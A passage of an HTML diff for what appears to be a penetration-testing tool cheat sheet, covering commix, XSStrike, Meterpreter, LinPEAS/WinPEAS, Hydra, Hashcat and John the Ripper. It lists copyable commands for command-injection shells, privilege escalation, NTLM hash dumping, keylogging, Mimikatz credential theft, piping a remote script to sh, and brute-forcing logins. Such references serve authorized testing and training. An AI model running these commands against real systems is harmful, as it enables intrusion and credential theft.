+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">search</td><td class="flag-desc"><b>Find modules</b> &mdash; Search by name, platform, CVE</td></tr><tr><td class="flag-name">use</td><td class="flag-desc"><b>Load module</b> &mdash; Load an exploit/payload/auxiliary</td></tr><tr><td class="flag-name">set</td><td class="flag-desc"><b>Configure</b> &mdash; Set module option</td></tr><tr><td class="flag-name">RHOSTS</td><td class="flag-desc"><b>Target</b> &mdash; Remote host(s) to attack</td></tr><tr><td class="flag-name">LHOST</td><td class="flag-desc"><b>Local IP</b> &mdash; Attacker IP for reverse shell</td></tr><tr><td class="flag-name">LPORT</td><td class="flag-desc"><b>Local port</b> &mdash; Attacker port for reverse connection</td></tr><tr><td class="flag-name">sessions</td><td class="flag-desc"><b>Manage shells</b> &mdash; List and interact with sessions</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://docs.metasploit.com" target="_blank" rel="noopener noreferrer">https://docs.metasploit.com</a></li><li><a href="https://github.com/rapid7/metasploit-framework" target="_blank" rel="noopener noreferrer">https://github.com/rapid7/metasploit-framework</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Exploitation" id="t19">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">19</div>
+    <div class="tool-info">
+      <div class="tool-name">commix <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Command Injection Exploiter)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Automated OS command injection detection and exploitation for web applications.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install commix</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Test GET param &mdash; Test GET parameter</span>
+<span class="cmd-line">commix --url='https://target.com/?host=INJECT'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Test POST param &mdash; Test POST param</span>
+<span class="cmd-line">commix --url='https://target.com/ping' --data='host=INJECT'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// From Burp request &mdash; Load Burp request file</span>
+<span class="cmd-line">commix -r request.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Get OS shell &mdash; Spawn interactive shell</span>
+<span class="cmd-line">commix --url='https://target.com/?h=test' --os-shell</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Increase level &mdash; More aggressive detection</span>
+<span class="cmd-line">commix --url='https://target.com/?q=test' --level=3</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">--url</td><td class="flag-desc"><b>URL</b> &mdash; Target URL with INJECT marker</td></tr><tr><td class="flag-name">--data</td><td class="flag-desc"><b>POST data</b> &mdash; POST body parameters</td></tr><tr><td class="flag-name">-r</td><td class="flag-desc"><b>Request file</b> &mdash; Load raw Burp request</td></tr><tr><td class="flag-name">--os-shell</td><td class="flag-desc"><b>OS shell</b> &mdash; Spawn interactive command shell</td></tr><tr><td class="flag-name">--level</td><td class="flag-desc"><b>Level</b> &mdash; Detection aggression 1-3</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/commixproject/commix" target="_blank" rel="noopener noreferrer">https://github.com/commixproject/commix</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Exploitation" id="t20">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">20</div>
+    <div class="tool-info">
+      <div class="tool-name">XSStrike <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Advanced XSS Detection Suite)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-web">Web</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Context-aware XSS scanner with DOM parsing and WAF detection. Generates smarter payloads than basic scanners.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">git clone https://github.com/s0md3v/XSStrike &amp;&amp; pip3 install -r requirements.txt</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Scan URL &mdash; Test URL for XSS</span>
+<span class="cmd-line">python3 xsstrike.py -u 'https://target.com/?q=test'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// POST data &mdash; POST parameter</span>
+<span class="cmd-line">python3 xsstrike.py -u 'https://target.com/search' --data 'q=test'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// DOM scan &mdash; DOM-based XSS</span>
+<span class="cmd-line">python3 xsstrike.py -u 'https://target.com/' --dom</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Crawl + scan &mdash; Crawl and test all params</span>
+<span class="cmd-line">python3 xsstrike.py -u 'https://target.com/' --crawl</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Blind XSS &mdash; Blind/stored XSS</span>
+<span class="cmd-line">python3 xsstrike.py -u 'https://target.com/?q=test' --blind</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-u</td><td class="flag-desc"><b>URL</b> &mdash; Target URL</td></tr><tr><td class="flag-name">--data</td><td class="flag-desc"><b>POST data</b> &mdash; POST body</td></tr><tr><td class="flag-name">--dom</td><td class="flag-desc"><b>DOM scan</b> &mdash; DOM-based XSS analysis</td></tr><tr><td class="flag-name">--crawl</td><td class="flag-desc"><b>Crawl</b> &mdash; Crawl entire website</td></tr><tr><td class="flag-name">--blind</td><td class="flag-desc"><b>Blind XSS</b> &mdash; Test for stored/blind XSS</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/s0md3v/XSStrike" target="_blank" rel="noopener noreferrer">https://github.com/s0md3v/XSStrike</a></li></ul>
+  </div>
+</div>
+</div>
+<div class="cat-section" data-cat="Post-Exploitation">
+  <div class="cat-header" style="background:linear-gradient(90deg,rgba(0,0,0,.35),transparent);border-left:3px solid #00ff88">
+    <span class="cat-icon">&#129302;</span>
+    <span class="cat-title" style="color:#00ff88">Post-Exploitation</span>
+    <span class="cat-count">2 tools</span>
+  </div>
+  <div class="tool-card" data-cat="Post-Exploitation" id="t21">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">21</div>
+    <div class="tool-info">
+      <div class="tool-name">Meterpreter <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Advanced In-Memory Shell)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-network">Network</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Metasploit's advanced post-exploitation shell. Runs in RAM only (no disk footprint), provides file system, privileges, pivoting, keylogging and more.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">Part of Metasploit — use msfvenom to generate stager</span><span class="install-pill">Set handler: use exploit/multi/handler</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// System info &mdash; OS, hostname, architecture, domain</span>
+<span class="cmd-line">sysinfo</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Current user &mdash; Show current user context</span>
+<span class="cmd-line">getuid</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Current privileges &mdash; List held Windows privileges</span>
+<span class="cmd-line">getprivs</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Escalate to SYSTEM &mdash; Try 4 escalation techniques automatically</span>
+<span class="cmd-line">getsystem</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Dump NTLM hashes &mdash; Extract local account hashes (needs SYSTEM)</span>
+<span class="cmd-line">hashdump</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Process list &mdash; Show all running processes</span>
+<span class="cmd-line">ps</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Migrate process &mdash; Move into PID 1234 (lsass/explorer for stability)</span>
+<span class="cmd-line">migrate 1234</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Upload file &mdash; Upload file to target</span>
+<span class="cmd-line">upload /local/nc.exe C:\\Windows\\Temp\\</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Download file &mdash; Download from target</span>
+<span class="cmd-line">download C:\\Users\\user\\passwords.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Get shell &mdash; Drop to native OS command prompt</span>
+<span class="cmd-line">shell</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Take screenshot &mdash; Capture target desktop</span>
+<span class="cmd-line">screenshot</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Start keylogger &mdash; Begin capturing keystrokes</span>
+<span class="cmd-line">keyscan_start</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Dump keystrokes &mdash; Print captured keys</span>
+<span class="cmd-line">keyscan_dump</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Port forward &mdash; Tunnel to internal host</span>
+<span class="cmd-line">portfwd add -l 8080 -p 80 -r 192.168.2.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Pivot routing &mdash; Route MSF traffic through this session</span>
+<span class="cmd-line">route add 192.168.2.0/24 1</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Load Kiwi/Mimikatz &mdash; Dump Windows credentials</span>
+<span class="cmd-line">load kiwi &amp;&amp; creds_all</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">getsystem</td><td class="flag-desc"><b>Privilege esc</b> &mdash; Named pipe / token duplication / RPCSS methods</td></tr><tr><td class="flag-name">hashdump</td><td class="flag-desc"><b>Hash dump</b> &mdash; Dumps SAM hashes — requires SYSTEM + lsass migration</td></tr><tr><td class="flag-name">migrate</td><td class="flag-desc"><b>Migrate</b> &mdash; Move payload into stable process</td></tr><tr><td class="flag-name">portfwd</td><td class="flag-desc"><b>Port forward</b> &mdash; Create tunnels to internal targets</td></tr><tr><td class="flag-name">route</td><td class="flag-desc"><b>Pivot</b> &mdash; Route Metasploit traffic through session</td></tr><tr><td class="flag-name">load kiwi</td><td class="flag-desc"><b>Mimikatz</b> &mdash; Load Kiwi for plaintext credential attacks</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://docs.metasploit.com/docs/using-metasploit/advanced/meterpreter/" target="_blank" rel="noopener noreferrer">https://docs.metasploit.com/docs/using-metasploit/advanced/meterpreter/</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Post-Exploitation" id="t22">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">22</div>
+    <div class="tool-info">
+      <div class="tool-name">LinPEAS / WinPEAS <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Privilege Escalation Scripts)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-network">Network</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Automated local privilege escalation enumeration. LinPEAS for Linux, WinPEAS for Windows. Checks SUID, cron, writable paths, weak services, stored credentials.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh</span><span class="install-pill">iwr https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEAS.exe -OutFile wp.exe</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Run from internet &mdash; Run LinPEAS without saving to disk</span>
+<span class="cmd-line">curl -L https://linpeas.sh | sh</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Run from disk &mdash; Execute after upload</span>
+<span class="cmd-line">chmod +x linpeas.sh &amp;&amp; ./linpeas.sh</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Run WinPEAS &mdash; Windows privilege escalation check</span>
+<span class="cmd-line">.\winpeas.exe</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Save output &mdash; Display + save results</span>
+<span class="cmd-line">./linpeas.sh 2&gt;&amp;1 | tee linpeas_output.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Via Meterpreter &mdash; Upload and execute via MSF</span>
+<span class="cmd-line">upload linpeas.sh /tmp/ &amp;&amp; shell</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Quiet mode &mdash; Less verbose — only important findings</span>
+<span class="cmd-line">./linpeas.sh -q</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-q</td><td class="flag-desc"><b>Quiet</b> &mdash; Reduce noise, show only interesting results</td></tr><tr><td class="flag-name">-a</td><td class="flag-desc"><b>All checks</b> &mdash; Include slow/thorough checks</td></tr><tr><td class="flag-name">2&gt;&amp;1</td><td class="flag-desc"><b>Redirect stderr</b> &mdash; Capture all output including errors</td></tr><tr><td class="flag-name">| tee</td><td class="flag-desc"><b>Tee output</b> &mdash; Display AND save simultaneously</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/carlospolop/PEASS-ng" target="_blank" rel="noopener noreferrer">https://github.com/carlospolop/PEASS-ng</a></li></ul>
+  </div>
+</div>
+</div>
+<div class="cat-section" data-cat="Password">
+  <div class="cat-header" style="background:linear-gradient(90deg,rgba(0,0,0,.35),transparent);border-left:3px solid #2a75ff">
+    <span class="cat-icon">&#128272;</span>
+    <span class="cat-title" style="color:#2a75ff">Password</span>
+    <span class="cat-count">3 tools</span>
+  </div>
+  <div class="tool-card" data-cat="Password" id="t23">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">23</div>
+    <div class="tool-info">
+      <div class="tool-name">Hydra <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Network Login Brute Forcer)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-network">Network</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Fast and flexible online password brute-force tool. Supports 50+ protocols: SSH, HTTP, FTP, RDP, SMB, SMTP, MySQL and more.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install hydra</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// SSH brute force &mdash; Brute force SSH login</span>
+<span class="cmd-line">hydra -l admin -P rockyou.txt ssh://192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// HTTP POST form &mdash; Web login form</span>
+<span class="cmd-line">hydra -L users.txt -P pass.txt target.com http-post-form '/login:user=^USER^&amp;pass=^PASS^:Invalid'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// HTTP GET form &mdash; GET-based login</span>
+<span class="cmd-line">hydra -l admin -P pass.txt target.com http-get-form '/login:user=^USER^&amp;pass=^PASS^:F=error'</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// FTP brute force &mdash; FTP authentication</span>
+<span class="cmd-line">hydra -l admin -P rockyou.txt ftp://192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// RDP brute force &mdash; Windows RDP</span>
+<span class="cmd-line">hydra -l administrator -P pass.txt rdp://192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Stop on success &mdash; -f = stop after first found cred</span>
+<span class="cmd-line">hydra -l admin -P pass.txt -f ssh://192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Thread control &mdash; -t = threads (default 16)</span>
+<span class="cmd-line">hydra -t 4 -l admin -P pass.txt ssh://192.168.1.10</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Verbose mode &mdash; -V = show every attempt</span>
+<span class="cmd-line">hydra -V -l admin -P pass.txt ssh://192.168.1.10</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-l</td><td class="flag-desc"><b>Single user</b> &mdash; One username</td></tr><tr><td class="flag-name">-L</td><td class="flag-desc"><b>User list</b> &mdash; File of usernames</td></tr><tr><td class="flag-name">-p</td><td class="flag-desc"><b>Single pass</b> &mdash; Single password</td></tr><tr><td class="flag-name">-P</td><td class="flag-desc"><b>Password list</b> &mdash; Password wordlist (rockyou.txt)</td></tr><tr><td class="flag-name">-f</td><td class="flag-desc"><b>Stop on first</b> &mdash; Stop after first valid credential</td></tr><tr><td class="flag-name">-V</td><td class="flag-desc"><b>Verbose</b> &mdash; Show every attempt</td></tr><tr><td class="flag-name">-t</td><td class="flag-desc"><b>Threads</b> &mdash; Concurrent tasks (default 16)</td></tr><tr><td class="flag-name">-e nsr</td><td class="flag-desc"><b>Extra checks</b> &mdash; n=empty pass, s=same as user, r=reversed user</td></tr><tr><td class="flag-name">^USER^</td><td class="flag-desc"><b>Username pos</b> &mdash; Placeholder in form string</td></tr><tr><td class="flag-name">^PASS^</td><td class="flag-desc"><b>Password pos</b> &mdash; Placeholder in form string</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://github.com/vanhauser-thc/thc-hydra" target="_blank" rel="noopener noreferrer">https://github.com/vanhauser-thc/thc-hydra</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Password" id="t24">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">24</div>
+    <div class="tool-info">
+      <div class="tool-name">Hashcat <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(GPU-Accelerated Hash Cracker)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-network">Password</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">World's fastest password cracker using GPU acceleration. Supports 300+ hash types: MD5, SHA1, NTLM, bcrypt, WPA2, JWT HMAC.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install hashcat</span><span class="install-pill">https://hashcat.net/hashcat/</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Identify hash type &mdash; Auto-detect hash format</span>
+<span class="cmd-line">hashcat --identify hash.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// MD5 dictionary &mdash; -m 0 = MD5, wordlist attack</span>
+<span class="cmd-line">hashcat -m 0 hash.txt rockyou.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// NTLM crack &mdash; -m 1000 = Windows NTLM hash</span>
+<span class="cmd-line">hashcat -m 1000 ntlm.txt rockyou.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// SHA256 crack &mdash; -m 1400 = SHA-256</span>
+<span class="cmd-line">hashcat -m 1400 sha256.txt rockyou.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Brute force 6 chars &mdash; -a 3 = mask/brute-force attack</span>
+<span class="cmd-line">hashcat -m 0 hash.txt -a 3 ?a?a?a?a?a?a</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Rules attack &mdash; Word transformation rules</span>
+<span class="cmd-line">hashcat -m 0 hash.txt rockyou.txt -r best64.rule</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// WPA2 crack &mdash; Crack captured WPA2 handshake</span>
+<span class="cmd-line">hashcat -m 22000 capture.hc22000 rockyou.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// JWT secret crack &mdash; Crack JWT HMAC-SHA256 secret</span>
+<span class="cmd-line">hashcat -a 0 -m 16500 jwt.txt wordlist.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Show cracked &mdash; Display results from potfile</span>
+<span class="cmd-line">hashcat -m 0 hash.txt rockyou.txt --show</span>
+</div>
+    <div class="slabel">Flag Reference</div><div style="overflow-x:auto"><table class="flags-table"><tr><th>Flag</th><th>Meaning &amp; When to Use</th></tr><tr><td class="flag-name">-m</td><td class="flag-desc"><b>Hash mode</b> &mdash; Hash type: 0=MD5 1000=NTLM 1800=sha512crypt 3200=bcrypt</td></tr><tr><td class="flag-name">-a</td><td class="flag-desc"><b>Attack mode</b> &mdash; 0=dict 1=combinator 3=brute-force 6=hybrid</td></tr><tr><td class="flag-name">-r</td><td class="flag-desc"><b>Rules</b> &mdash; Word mangling rules file</td></tr><tr><td class="flag-name">--show</td><td class="flag-desc"><b>Show</b> &mdash; Print cracked passwords from potfile</td></tr><tr><td class="flag-name">?a ?l ?u ?d</td><td class="flag-desc"><b>Mask charset</b> &mdash; ?l=lower ?u=upper ?d=digit ?s=special ?a=all</td></tr><tr><td class="flag-name">-w</td><td class="flag-desc"><b>Workload</b> &mdash; 1=low 2=default 3=high 4=max (GPU intensive)</td></tr></table></div>
+    <div class="slabel">References</div><ul class="ref-list"><li><a href="https://hashcat.net/wiki/" target="_blank" rel="noopener noreferrer">https://hashcat.net/wiki/</a></li><li><a href="https://hashcat.net/wiki/doku.php?id=hashcat" target="_blank" rel="noopener noreferrer">https://hashcat.net/wiki/doku.php?id=hashcat</a></li></ul>
+  </div>
+</div>
+<div class="tool-card" data-cat="Password" id="t25">
+  <div class="tool-header" onclick="toggleTool(this)">
+    <div class="tool-num">25</div>
+    <div class="tool-info">
+      <div class="tool-name">John the Ripper <span style="font-family:var(--mono);font-size:10px;color:var(--text3);font-weight:300">(Classic Password Cracker)</span></div>
+      <div class="tool-badges">
+        <span class="badge b-active">Active</span>
+        <span class="badge b-network">Password</span>
+        <span class="badge b-free">FREE</span>
+      </div>
+    </div>
+    <span class="chev">&#9662;</span>
+  </div>
+  <div class="tool-body collapsed">
+    <div class="slabel">What It Does</div>
+    <div class="tool-desc">Classic password cracker with auto hash detection. Best for Linux shadow files, ZIP/RAR/PDF/SSH key passwords with the Jumbo version.</div>
+    <div class="slabel">Install</div>
+    <div class="install-row"><span class="install-pill">sudo apt install john</span><span class="install-pill">https://github.com/openwall/john  (Jumbo version recommended)</span></div>
+    <div class="slabel">Commands &amp; Examples</div>
+    <div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Auto crack &mdash; Auto-detect hash type and crack</span>
+<span class="cmd-line">john hash.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// With wordlist &mdash; Dictionary attack</span>
+<span class="cmd-line">john hash.txt --wordlist=rockyou.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Show results &mdash; Display cracked passwords</span>
+<span class="cmd-line">john hash.txt --show</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Unshadow + crack &mdash; Linux shadow crack</span>
+<span class="cmd-line">unshadow /etc/passwd /etc/shadow &gt; combined.txt &amp;&amp; john combined.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Specific format &mdash; Force hash format</span>
+<span class="cmd-line">john hash.txt --format=NT --wordlist=rockyou.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Crack ZIP &mdash; ZIP file password</span>
+<span class="cmd-line">zip2john secret.zip &gt; z.hash &amp;&amp; john z.hash</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Crack SSH key &mdash; SSH private key passphrase</span>
+<span class="cmd-line">ssh2john id_rsa &gt; s.hash &amp;&amp; john s.hash --wordlist=rockyou.txt</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Crack RAR &mdash; RAR file password</span>
+<span class="cmd-line">rar2john secret.rar &gt; r.hash &amp;&amp; john r.hash</span>
+</div><div class="cmd-block" style="margin-bottom:6px">
+<button class="copy-btn" onclick="copyCmd(this)">COPY</button>
+<span class="cmd-comment">// Rules &mdash; Apply mangling rules</span>
